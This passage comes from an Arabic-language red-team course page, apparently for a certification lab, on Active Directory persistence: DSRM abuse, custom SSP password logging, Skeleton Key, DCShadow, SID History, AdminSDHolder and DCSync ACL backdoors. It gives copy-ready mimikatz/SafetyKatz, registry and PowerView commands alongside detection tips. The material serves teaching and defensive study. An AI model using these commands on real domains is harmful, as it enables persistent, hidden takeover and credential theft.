+<li><code>HTTP</code> ‏→‏ WinRM / PowerShell Remoting (+ <code>WSMAN</code> أحيانًا)‏.‏</li>
+<li><code>LDAP</code> ‏→‏ DCSync (لو السيرفر DC)‏.‏</li>
+<li><code>MSSQLSvc</code> ‏→‏ دخول SQL Server‏.‏</li>
+</ul>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span><span class="sig low" role="img" aria-label="هادي"></span> أهدى تقنية tickets لأنها مش بتكلّم الـ DC‏.‏ عيبها إن مداها محدود‏.‏ لو استهدفت <code>LDAP</code> على الـ DC تقدر تعمل DCSync بيها‏.‏</p>
+<h2 id="AD-Domain-Persistence-s19"><span class="num">4‏.‏</span> DSRM (Directory Services Restore Mode) <a class="anchor" href="#AD-Domain-Persistence-s19" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/GhostPack/SafetyKatz"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/SafetyKatz</a></p>
+<h3 id="AD-Domain-Persistence-s20">الفكرة <a class="anchor" href="#AD-Domain-Persistence-s20" aria-label="لينك القسم ده">#</a></h3>
+<p><strong>DSRM</strong> هو وضع إقلاع خاص للـ DC بيُستخدم لما خدمة AD تفشل‏.‏ كل DC فيه <strong>Local Administrator</strong> اسمه &quot;Administrator&quot; باسورده هو <strong>الـ DSRM password</strong> (اللي بتتحدد وقت ترقية السيرفر لـ DC أو بـ <code>ntdsutil</code>)‏.‏ الحساب ده‏:‏</p>
+<ul>
+<li><strong>محلي</strong> على الـ DC (مش حساب دومين) ‏←‏ الـ hash بتاعه في الـ <strong>SAM</strong> مش NTDS‏.‏</li>
+<li><strong>نادرًا ما بيتغيّر</strong> باسورده ‏←‏ persistence ممتازة‏.‏</li>
+<li>أطول عمرًا من <code>krbtgt</code> من حيث الإهمال (أطول منه بس الـ <strong>DPAPI Domain Backup Keys</strong>)‏.‏</li>
+</ul>
+<figure><img src="images/4.png" alt="DSRM password أثناء ترقية السيرفر لـ DC" width="540" height="397" loading="lazy" decoding="async"><figcaption>الـ DSRM password بيتحدد مرة واحدة وقت ترقية السيرفر لـ Domain Controller (أو بـ <code>ntdsutil</code>)‏،‏ وغالبًا بيتنسي ومبيتغيّرش ‏←‏ ده اللي بيخلّيه persistence قوية‏.‏</figcaption></figure>
+<h3 id="AD-Domain-Persistence-s21">خطوات الاستغلال <a class="anchor" href="#AD-Domain-Persistence-s21" aria-label="لينك القسم ده">#</a></h3>
+<figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart TD
+    A[1. امتلاك Domain Admin] --&gt; B[2. استخرج DSRM hash من SAM على الـ DC]
+    B --&gt; C[3. عدّل Registry: DsrmAdminLogonBehavior = 2]
+    C --&gt; D[4. Pass-the-Hash بحساب DSRM على الـ DC]
+    D --&gt; E[Shell على الـ DC]</pre></figure>
+<h4 id="AD-Domain-Persistence-s22">1) استخرج الـ DSRM hash (محتاج DA) <a class="anchor" href="#AD-Domain-Persistence-s22" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>SafetyKatz.exe &quot;token::elevate&quot; &quot;lsadump::sam&quot; &quot;exit&quot;</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بيقرا الـ <strong>SAM</strong> المحلي بتاع الـ DC‏.‏ أول entry للـ &quot;Administrator&quot; هو الـ DSRM hash — <strong>مختلف تمامًا</strong> عن hash الـ Domain Administrator‏.‏</p>
+<h4 id="AD-Domain-Persistence-s23">2) عدّل الـ Registry (النقطة الحرجة ) <a class="anchor" href="#AD-Domain-Persistence-s23" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>winrs -r:dcorp-dc cmd
+reg add &quot;HKLM\System\CurrentControlSet\Control\Lsa&quot; /v &quot;DsrmAdminLogonBehavior&quot; /t REG_DWORD /d 2 /f</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> افتراضيًا حساب DSRM <strong>ممنوع من الـ network logon</strong> (مصمّم للـ console بس)‏.‏ القيمة <code>2</code> بتسمح له يعمل network logon بالـ hash‏.‏ ⚠️ <strong>أي تعديل على المفتاح ده = حادثة أمنية واضحة</strong> (Blue Team بيعمل alert عليه)‏.‏</p>
+<h4 id="AD-Domain-Persistence-s24">3) Pass-the-Hash <a class="anchor" href="#AD-Domain-Persistence-s24" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>SafetyKatz.exe &quot;sekurlsa::pth /domain:dcorp-dc /user:Administrator /ntlm:&lt;NTLM_HASH&gt; /run:powershell.exe&quot;</code></pre></div>
+<p class="k k-note"><strong>مهم‏:‏</strong></p>
+<ul>
+<li>بنحدد <strong>اسم الـ DC</strong> (<code>/domain:dcorp-dc</code>) مش اسم الدومين‏،‏ لأنه حساب <strong>محلي</strong>‏.‏</li>
+<li>Kerberos مبيدعمش IP ‏←‏ لو هتستخدم IP لازم تضيف الـ DC لـ TrustedHosts وتستخدم NTLM‏.‏</li>
+</ul>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Set-Item WSMan:\localhost\Client\TrustedHosts -Value &quot;172.16.2.1&quot; -Force
+Enter-PSSession -ComputerName 172.16.2.1 -Authentication NegotiateWithImplicitCredential</code></pre></div>
+<p class="k k-opsec"><strong>الكشف‏:‏</strong> راقب تعديل <code>DsrmAdminLogonBehavior</code>‏،‏ وأي NTLM auth للـ DC‏،‏ وقراءة الـ SAM على الـ DC‏.‏ امنع NTLM لو تقدر‏،‏ ودوّر الـ DSRM password يدوي كل فترة‏.‏</p>
+<h2 id="AD-Domain-Persistence-s25"><span class="num">5‏.‏</span> Custom SSP (Security Support Provider) <a class="anchor" href="#AD-Domain-Persistence-s25" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/gentilkiwi/mimikatz"><svg aria-hidden="true"><use href="#i-git"/></svg>gentilkiwi/mimikatz</a></p>
+<h3 id="AD-Domain-Persistence-s26">الفكرة <a class="anchor" href="#AD-Domain-Persistence-s26" aria-label="لينك القسم ده">#</a></h3>
+<p>الـ <strong>SSP</strong> هو DLL بتوفّر طريقة للتطبيق إنه يعمل authentication من غير ما يعرف تفاصيل البروتوكول‏.‏ أمثلة من مايكروسوفت‏:‏ NTLM‏،‏ Kerberos‏،‏ WDigest‏،‏ CredSSP‏.‏ mimikatz معاه SSP خاص بيه (<strong><code>mimilib.dll</code></strong>) بيسجّل <strong>كل</strong> الـ logons المحلية — بما فيها باسوردات حسابات الخدمات والأجهزة — <strong>clear text</strong> على السيرفر‏.‏</p>
+<h3 id="AD-Domain-Persistence-s27">الطريقة 1‏:‏ Drop DLL + Registry <a class="anchor" href="#AD-Domain-Persistence-s27" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Copy-Item .\mimilib.dll C:\Windows\System32\
+$packages = Get-ItemProperty &quot;HKLM:\SYSTEM\CurrentControlSet\Control\Lsa\OSConfig\&quot; -Name 'Security Packages' | select -ExpandProperty 'Security Packages'
+$packages += &quot;mimilib&quot;
+Set-ItemProperty &quot;HKLM:\SYSTEM\CurrentControlSet\Control\Lsa\OSConfig\&quot; -Name 'Security Packages' -Value $packages
+Set-ItemProperty &quot;HKLM:\SYSTEM\CurrentControlSet\Control\Lsa\&quot; -Name 'Security Packages' -Value $packages</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بتحط <code>mimilib.dll</code> في System32 وتضيفها لقائمة الـ Security Packages‏.‏ بعد <strong>reboot</strong> LSASS بيحمّلها‏،‏ وتبدأ تسجّل‏.‏ دي الطريقة الأثبت (بتعيش بعد الـ reboot)‏.‏</p>
+<h3 id="AD-Domain-Persistence-s28">الطريقة 2‏:‏ Inject في LSASS (في الذاكرة) <a class="anchor" href="#AD-Domain-Persistence-s28" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>SafetyKatz.exe -Command '&quot;misc::memssp&quot;'</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بيحقن الـ SSP مباشرةً في LSASS من غير ما يكتب DLL على الديسك ولا يحتاج reboot‏.‏ ⚠️ مش ثابت قوي مع Server 2019 / 2022‏،‏ وبيختفي مع الـ reboot‏.‏</p>
+<p class="k k-note"><strong>النتيجة‏:‏</strong> كل الـ logons المحلية على الـ DC بتتسجّل في‏:‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>C:\Windows\System32\mimilsa.log</code></pre></div>
+<p class="k k-opsec"><strong>الكشف‏:‏</strong> راقب التعديل على مفتاح <code>Security Packages</code>‏،‏ وأي DLL جديدة بتتحمّل في LSASS‏،‏ ووجود <code>mimilsa.log</code>‏.‏</p>
+<h2 id="AD-Domain-Persistence-s29"><span class="num">6‏.‏</span> Skeleton Key <a class="anchor" href="#AD-Domain-Persistence-s29" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/gentilkiwi/mimikatz"><svg aria-hidden="true"><use href="#i-git"/></svg>gentilkiwi/mimikatz</a></p>
+<h3 id="AD-Domain-Persistence-s30">الفكرة <a class="anchor" href="#AD-Domain-Persistence-s30" aria-label="لينك القسم ده">#</a></h3>
+<p>بيعمل patch لـ <strong>LSASS على الـ DC</strong> في الذاكرة بحيث يقبل <strong>باسورد ماستر واحد</strong> (<code>mimikatz</code> افتراضيًا) لـ <strong>أي</strong> حساب في الدومين — <strong>من غير ما يغيّر الباسوردات الأصلية</strong> (اليوزر لسه يقدر يدخل بباسورده العادي‏،‏ وإنت تدخل بالماستر)‏.‏</p>
+<figure><img src="images/diag-skeleton-key.png" alt="Skeleton Key – باسورد ماستر في ذاكرة الـ DC" width="1500" height="627" loading="lazy" decoding="async"><figcaption>(1) <code>misc::skeleton</code> بيعمل patch لـ LSASS على الـ DC ‏←‏ (2) الباسورد الحقيقي لسه شغال فمحدش بياخد باله ‏←‏ (3-4) أي حساب يدخل بالباسورد <code>mimikatz</code> ‏←‏ (5) أول reboot للـ DC الـ patch بيروح‏.‏</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>SafetyKatz.exe &quot;privilege::debug&quot; &quot;misc::skeleton&quot; &quot;exit&quot;</code></pre></div>
+<p class="k k-note"><strong>الاستخدام بعد كده‏:‏</strong> تقدر تدخل بأي يوزر بالباسورد <code>mimikatz</code>‏:‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Enter-PSSession -ComputerName dcorp-dc -Credential dcorp\Administrator
+<span class="c"># <bdi dir="rtl">الباسورد: mimikatz</bdi></span></code></pre></div>
+<p class="k k-opsec"><strong>OPSEC / البقاء‏:‏</strong> 🔥 الأضعف في البقاء — بيعيش في <strong>ذاكرة LSASS بس</strong>‏،‏ فأول reboot للـ DC بيختفي‏.‏ كمان بيقع لو <strong>Credential Guard / LSA Protection (RunAsPPL)</strong> شغّال (محتاج تتخطاه بـ driver)‏.‏ بيدعم بس حسابات الـ RC4/DES افتراضيًا (الـ AES بيقع)‏.‏</p>
+<p class="k k-warn"><strong>من الكورس‏:‏</strong> Skeleton Key <strong>مش OPSEC safe</strong>‏،‏ ومعروف إنه <strong>بيعمل مشاكل مع AD CS</strong>‏.‏ ممكن يتحقن ريموت على DC معيّن (محتاج DA)‏:‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>SafetyKatz.exe '&quot;privilege::debug&quot; &quot;misc::skeleton&quot;' -ComputerName dcorp-dc.dollarcorp.moneycorp.local</code></pre></div>
+<h2 id="AD-Domain-Persistence-s31"><span class="num">7‏.‏</span> DCShadow <a class="anchor" href="#AD-Domain-Persistence-s31" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/gentilkiwi/mimikatz"><svg aria-hidden="true"><use href="#i-git"/></svg>gentilkiwi/mimikatz</a></p>
+<h3 id="AD-Domain-Persistence-s32">الفكرة <a class="anchor" href="#AD-Domain-Persistence-s32" aria-label="لينك القسم ده">#</a></h3>
+<p>بيسجّل جهاز إنت متحكم فيه كـ <strong>Domain Controller مزيّف</strong> مؤقتًا‏،‏ ويستخدم <strong>replication</strong> عشان يدفع تعديلات على AD (زي إضافة SID History‏،‏ تغيير ACL‏،‏ تعديل <code>primaryGroupID</code>) <strong>من غير ما تعدّي على الـ DC الحقيقي بشكل عادي</strong> — فبتتخطى أغلب الـ logging اللي على التعديلات المباشرة‏.‏</p>
+<figure><img src="images/diag-dcshadow.png" alt="DCShadow – DC مزيّف بيدفع تعديلات" width="1500" height="703" loading="lazy" decoding="async"><figcaption>(1) mimikatz كـ SYSTEM بيجهّز التعديل ويستنى كـ DC مزيّف ‏←‏ (2) بيسجّل <code>nTDSDSA</code> وSPNs مؤقتة في الـ Configuration partition ‏←‏ (3) <code>/push</code> ‏←‏ (4) الـ DC الحقيقي بيسحب التعديل بالـ replication العادي ‏←‏ (5) التعديل بيتطبّق <strong>من غير Event 5136</strong> على الـ DC ‏←‏ (6) الكائنات المؤقتة بتتمسح‏.‏</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">Terminal 1 (كـ SYSTEM): بيبدأ الـ DC المزيّف</bdi></span>
+mimikatz # !+
+mimikatz # !processtoken
+mimikatz # lsadump::dcshadow /object:&lt;target-user&gt; /attribute:sidHistory /value:S-1-5-21-...-519
+
+<span class="c"># <bdi dir="rtl">Terminal 2 (كـ Domain Admin): بيدفع (push) التعديل</bdi></span>
+mimikatz # lsadump::dcshadow /push</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> محتاج صلاحيات عالية (DA أو ما يعادلها)‏.‏ بيعمل التعديل عن طريق الـ replication protocol نفسه اللي بيستخدمه الـ DCs مع بعض‏،‏ فالتعديل بيبان كأنه جاي من DC شرعي — أهدى بكتير من تعديل مباشر‏.‏</p>
+<p class="k k-opsec"><strong>الكشف‏:‏</strong> راقب تسجيل أجهزة جديدة كـ DC (تغييرات في <code>Configuration</code> partition)‏،‏ و replication من مصادر مش معروفة‏.‏</p>
+<blockquote>
+<p class="k k-lab"><strong>مثال تطبيقي‏:‏ Domain Admin من غير ما تظهر في <code>member</code></strong><br>
+معانا DA مؤقت وعايزين باب خلفي هادي‏.‏ من جهازنا كـ SYSTEM‏:‏ <code>lsadump::dcshadow /object:student1 /attribute:primaryGroupID /value:512</code>‏،‏ وفي terminal تاني كـ DA‏:‏ <code>lsadump::dcshadow /push</code> ‏←‏ الـ primary group بتاع <code>student1</code> بقى <strong>Domain Admins</strong> (RID 512)‏.‏ العضوية دي <strong>مش بتظهر في الـ <code>member</code> attribute</strong> بتاع الجروب‏،‏ والتعديل جه بالـ replication فمفيش 5136 على الـ DC‏.‏ 💡 للكشف‏:‏ <code>Get-ADUser -Filter {primaryGroupID -ne 513}</code>‏.‏</p>
+</blockquote>
+<h2 id="AD-Domain-Persistence-s33"><span class="num">8‏.‏</span> SID History <a class="anchor" href="#AD-Domain-Persistence-s33" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/gentilkiwi/mimikatz"><svg aria-hidden="true"><use href="#i-git"/></svg>gentilkiwi/mimikatz</a></p>
+<h3 id="AD-Domain-Persistence-s34">الفكرة <a class="anchor" href="#AD-Domain-Persistence-s34" aria-label="لينك القسم ده">#</a></h3>
+<p>خاصية <strong><code>sidHistory</code></strong> أصلها ليجيتيميت (بتستخدم في الـ migrations عشان اليوزر يحتفظ بصلاحياته القديمة)‏.‏ كـ persistence‏:‏ بتضيف <strong>SID بتاع Domain Admins / Enterprise Admins</strong> للـ <code>sidHistory</code> بتاع يوزر عادي تتحكم فيه ‏←‏ اليوزر ده بياخد صلاحيات الجروبات دي <strong>من غير ما يكون عضو فيها</strong> (مش بيظهر في <code>Get-ADGroupMember &#39;Domain Admins&#39;</code>)‏.‏</p>
+<figure><img src="images/diag-sid-history.png" alt="SID History – يوزر عادي شايل SID الـ Domain Admins" width="1500" height="551" loading="lazy" decoding="async"><figcaption>(1) مرة واحدة كـ DA‏:‏ <code>-512</code> (أو <code>-519</code>) يتضاف لـ <code>sidHistory</code> بتاع <code>student1</code> ‏←‏ (2-3) أي logon بعد كده الـ TGT بيشيل الـ SID ده في <strong>ExtraSids</strong> جوه الـ PAC ‏←‏ (4) أي resource بيشوفه كـ Domain Admin‏.‏</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">عن طريق DCShadow (أهدى)</bdi></span>
+mimikatz # lsadump::dcshadow /object:student1 /attribute:sidHistory /value:S-1-5-21-...-512
+
+<span class="c"># <bdi dir="rtl">أو بـ mimikatz sid::patch + sid::add (على نسخ قديمة)</bdi></span>
+mimikatz # sid::add /sam:student1 /new:S-1-5-21-...-519</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> <code>-519</code> = Enterprise Admins‏،‏ <code>-512</code> = Domain Admins‏.‏ بعد الإضافة‏،‏ أي تذكرة لليوزر ده بتشيل الـ SIDs دي في الـ PAC ‏←‏ صلاحيات كاملة‏.‏</p>
+<p class="k k-opsec"><strong>الكشف‏:‏</strong> <code>Get-ADUser -LDAPFilter &#39;(sidHistory=*)&#39; -Properties sidHistory</code> — أي يوزر عادي عنده sidHistory لجروب مميز = مريب جدًا‏.‏</p>
+<h2 id="AD-Domain-Persistence-s35"><span class="num">9‏.‏</span> AdminSDHolder <a class="anchor" href="#AD-Domain-Persistence-s35" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/PowerShellMafia/PowerSploit"><svg aria-hidden="true"><use href="#i-git"/></svg>PowerShellMafia/PowerSploit</a>
+<a class="tool" dir="ltr" href="https://github.com/samratashok/RACE"><svg aria-hidden="true"><use href="#i-git"/></svg>samratashok/RACE</a></p>
+<h3 id="AD-Domain-Persistence-s36">الفكرة <a class="anchor" href="#AD-Domain-Persistence-s36" aria-label="لينك القسم ده">#</a></h3>
+<p><strong>AdminSDHolder</strong> هو object في الـ System container بيخزّن <strong>قالب الصلاحيات (ACL template)</strong> للجروبات المحمية (Protected Groups) زي Domain Admins و Enterprise Admins و Administrators و Backup Operators‏.‏ عملية اسمها <strong>SDProp</strong> بتشتغل <strong>كل ساعة</strong> وبتقارن الـ ACL بتاع الجروبات المحمية بالـ ACL بتاع AdminSDHolder‏،‏ وأي فرق <strong>بتكتبه فوق</strong>‏.‏</p>
+<figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart LR
+    A[DA: ضيف نفسك FullControl&lt;br/&gt;على AdminSDHolder ACL] --&gt; B[SDProp يشتغل كل ساعة]
+    B --&gt; C[بينسخ الـ ACL على&lt;br/&gt;Domain Admins وكل جروب محمي]
+    C --&gt; D[إنت معاك FullControl على Domain Admins&lt;br/&gt;من غير ما تكون عضو فيه]</pre></figure>
+<p class="k k-note"><strong>ليه خطير؟</strong> حتى لو الـ admin شال صلاحياتك من جروب Domain Admins‏،‏ SDProp هيرجّعها خلال ساعة من AdminSDHolder — persistence بتصلّح نفسها‏.‏</p>
+<h3 id="AD-Domain-Persistence-s37">الاستغلال (كـ Domain Admin) <a class="anchor" href="#AD-Domain-Persistence-s37" aria-label="لينك القسم ده">#</a></h3>
+<h4 id="AD-Domain-Persistence-s38">إضافة FullControl <a class="anchor" href="#AD-Domain-Persistence-s38" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Add-DomainObjectAcl -TargetIdentity 'CN=AdminSDHolder,CN=System,DC=dollarcorp,DC=moneycorp,DC=local' -PrincipalIdentity student1 -Rights All -Verbose
+
+<span class="c"># <bdi dir="ltr">RACE + AD Module</bdi></span>
+Set-DCPermissions -Method AdminSDHolder -SAMAccountName student1 -Right GenericAll -DistinguishedName 'CN=AdminSDHolder,CN=System,DC=dollarcorp,DC=moneycorp,DC=local' -Verbose</code></pre></div>
+<h4 id="AD-Domain-Persistence-s39">أو صلاحيات أضيق (أهدى) <a class="anchor" href="#AD-Domain-Persistence-s39" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">ResetPassword بس</bdi></span>
+Add-DomainObjectAcl -TargetIdentity 'CN=AdminSDHolder,CN=System,...' -PrincipalIdentity student1 -Rights ResetPassword -Verbose
+<span class="c"># <bdi dir="rtl">WriteMembers بس</bdi></span>
+Add-DomainObjectAcl -TargetIdentity 'CN=AdminSDHolder,CN=System,...' -PrincipalIdentity student1 -Rights WriteMembers -Verbose</code></pre></div>
+<h4 id="AD-Domain-Persistence-s40">شغّل SDProp يدوي (بدل ما تستنى ساعة) <a class="anchor" href="#AD-Domain-Persistence-s40" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Invoke-SDPropagator -timeoutMinutes 1 -showProgress -Verbose
+Invoke-SDPropagator -taskname FixUpInheritance -timeoutMinutes 1 -showProgress -Verbose  <span class="c"> # <bdi dir="rtl">لـ ما قبل Server 2008</bdi></span></code></pre></div>
+<h4 id="AD-Domain-Persistence-s41">اتأكد إن الصلاحية اتطبّقت <a class="anchor" href="#AD-Domain-Persistence-s41" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainObjectAcl -Identity 'Domain Admins' -ResolveGUIDs | ?{$_.SecurityIdentifier -eq (ConvertTo-SID student1)}
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+(Get-Acl -Path 'AD:\CN=Domain Admins,CN=Users,DC=dollarcorp,DC=moneycorp,DC=local').Access | ?{$_.IdentityReference -match 'student1'}</code></pre></div>
+<h4 id="AD-Domain-Persistence-s42">استغلّ الصلاحية <a class="anchor" href="#AD-Domain-Persistence-s42" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">FullControl / WriteMembers <i>→</i> ضيف نفسك لـ Domain Admins</bdi></span>
+Add-DomainGroupMember -Identity 'Domain Admins' -Members student1 -Verbose
+Add-ADGroupMember -Identity 'Domain Admins' -Members student1
+
+<span class="c"># <bdi dir="rtl">ResetPassword <i>→</i> غيّر باسورد أي أدمن</bdi></span>
+Set-ADAccountPassword -Identity &lt;admin&gt; -NewPassword (ConvertTo-SecureString &quot;&lt;new&gt;&quot; -AsPlainText -Force) -Reset</code></pre></div>
+<p class="k k-opsec"><strong>الكشف‏:‏</strong> راقب الـ ACL بتاع AdminSDHolder (المفروض يفضل default)‏.‏ دوّر على اليوزرز اللي <code>adminCount=1</code>‏:‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Get-ADObject -LDAPFilter &quot;(&amp;(admincount=1)(|(objectcategory=person)(objectcategory=group)))&quot; -Properties MemberOf,Created,Modified,AdminCount</code></pre></div>
+<blockquote>
+<p class="k k-lab"><strong>مثال تطبيقي‏:‏ الصلاحية بترجع لوحدها</strong><br>
+كـ DA ضفنا <code>studentx</code> بـ <strong>FullControl</strong> على <code>CN=AdminSDHolder,CN=System</code> ‏←‏ <code>Invoke-SDPropagator</code> (أو استنينا ساعة) ‏←‏ الـ ACE اتنسخ على <strong>Domain Admins</strong> و <strong>Administrators</strong> وباقي الـ protected groups‏.‏ الـ blue team شالونا من Domain Admins <strong>وشالوا الـ ACE من على الجروب نفسه</strong> ‏←‏ بعد أقل من ساعة SDProp رجّعه تاني ‏←‏ <code>Add-DomainGroupMember -Identity &#39;Domain Admins&#39; -Members studentx</code> ✅‏.‏ الحل الوحيد إنهم يلاقوا الـ ACE على <strong>AdminSDHolder نفسه</strong>‏.‏</p>
+</blockquote>
+<h2 id="AD-Domain-Persistence-s43"><span class="num">10‏.‏</span> ACL Backdoors على الـ Domain Root (DCSync Persistence) <a class="anchor" href="#AD-Domain-Persistence-s43" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/PowerShellMafia/PowerSploit"><svg aria-hidden="true"><use href="#i-git"/></svg>PowerShellMafia/PowerSploit</a></p>
+<h3 id="AD-Domain-Persistence-s44">الفكرة <a class="anchor" href="#AD-Domain-Persistence-s44" aria-label="لينك القسم ده">#</a></h3>
+<p>بدل ما تفضل Domain Admin (واضح)‏،‏ بتدّي يوزر عادي صلاحيات <strong>DCSync</strong> على الـ domain root‏.‏ اليوزر ده يقدر بعدها يسحب hashes أي حد (بما فيهم krbtgt) في أي وقت من غير ما يكون في أي جروب مميز‏.‏</p>
+<figure><img src="images/diag-dcsync-acl.png" alt="DCSync rights كـ backdoor على الـ domain root" width="1500" height="551" loading="lazy" decoding="async"><figcaption>(1) مرة واحدة كـ DA‏:‏ 3 ACEs لـ <code>studentx</code> على الـ domain root (<code>Get-Changes</code> و <code>Get-Changes-All</code> و <code>In-Filtered-Set</code>) ‏←‏ (2) حتى لو خسرنا الـ DA الـ ACEs فاضلة ‏←‏ (3-4) <code>studentx</code> يعمل DCSync لـ krbtgt في أي وقت‏.‏</figcaption></figure>
+<h3 id="AD-Domain-Persistence-s45">إضافة صلاحيات DCSync <a class="anchor" href="#AD-Domain-Persistence-s45" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Add-DomainObjectAcl -TargetIdentity 'DC=dollarcorp,DC=moneycorp,DC=local' -PrincipalIdentity student1 -Rights DCSync -PrincipalDomain dollarcorp.moneycorp.local -TargetDomain dollarcorp.moneycorp.local -Verbose
+
+<span class="c"># <bdi dir="ltr">AD Module + RACE</bdi></span>
+Set-ADACL -SamAccountName student1 -DistinguishedName 'DC=dollarcorp,DC=moneycorp,DC=local' -GUIDRight DCSync -Verbose</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> <code>-Rights DCSync</code> بيضيف الـ 3 صلاحيات المطلوبة‏:‏ <strong>Replicating Directory Changes</strong>‏،‏ <strong>Replicating Directory Changes All</strong>‏،‏ و <strong>Replicating Directory Changes In Filtered Set</strong>‏.‏ أي يوزر معاه الاتنين الأولين يقدر يعمل DCSync‏.‏</p>
+<h3 id="AD-Domain-Persistence-s46">اتأكد وشغّل DCSync <a class="anchor" href="#AD-Domain-Persistence-s46" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">اتأكد إن اليوزر معاه الصلاحية</bdi></span>
+Get-ObjectAcl -DistinguishedName &quot;DC=dollarcorp,DC=moneycorp,DC=local&quot; -ResolveGUIDs | ?{($_.IdentityReference -match &quot;student1&quot;) -and (($_.ObjectType -match 'replication') -or ($_.ActiveDirectoryRights -match 'GenericAll'))}
+
+<span class="c"># <bdi dir="rtl">نفّذ DCSync</bdi></span>
+SafetyKatz.exe &quot;lsadump::dcsync /user:dcorp\krbtgt&quot; &quot;exit&quot;
+Invoke-Mimikatz -Command '&quot;lsadump::dcsync /user:dcorp\Administrator&quot;'</code></pre></div>
+<p class="k k-opsec"><strong>الكشف‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> الـ DCSync نفسه = DsReplicaGetChanges من IP مش DC = MDI بيكشفه كـ &quot;Suspicious replication&quot;‏.‏ راقب أي إضافة لصلاحيات replication على الـ domain root‏.‏</p>
+<h2 id="AD-Domain-Persistence-s47"><span class="num">11‏.‏</span> Shadow Credentials (msDS-KeyCredentialLink) <a class="anchor" href="#AD-Domain-Persistence-s47" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/eladshamir/Whisker"><svg aria-hidden="true"><use href="#i-git"/></svg>eladshamir/Whisker</a>
+<a class="tool" dir="ltr" href="https://github.com/ShutdownRepo/pywhisker"><svg aria-hidden="true"><use href="#i-git"/></svg>ShutdownRepo/pyWhisker</a>
+<a class="tool" dir="ltr" href="https://github.com/ly4k/Certipy"><svg aria-hidden="true"><use href="#i-git"/></svg>ly4k/Certipy</a></p>
+<h3 id="AD-Domain-Persistence-s48">الفكرة <a class="anchor" href="#AD-Domain-Persistence-s48" aria-label="لينك القسم ده">#</a></h3>
